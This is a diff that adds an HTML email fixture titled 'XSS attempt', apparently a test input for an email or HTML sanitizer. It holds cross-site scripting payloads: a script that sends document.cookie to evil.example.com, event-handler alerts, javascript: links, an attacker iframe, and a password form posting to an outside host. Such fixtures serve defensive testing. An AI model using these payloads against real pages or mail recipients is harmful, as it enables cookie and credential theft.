@@ -1,0 +1,14 @@
+From: Jan Kowalski <jan@example.com>
+To: Anna Nowak <anna@example.org>
+Date: Mon, 15 Jan 2024 10:30:00 +0100
+Message-ID: <m29@example.com>
+Subject: XSS attempt
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><body onload="alert(1)"><script>document.location='https://evil.example.com/?c='+document.cookie</script>
+<p onclick="steal()">Click <a href="javascript:alert(2)">here</a> or <a href="https://example.com/" target="_blank">there</a></p>
+<img src=x onerror="alert(3)"><iframe src="https://evil.example.com/frame"></iframe>
+<form action="https://evil.example.com/post"><input name="pw" type="password"><button>Send</button></form>
+<div style="background:url(https://evil.example.com/bg.png)">styled</div>
+<svg onload="alert(4)"></svg></body></html>
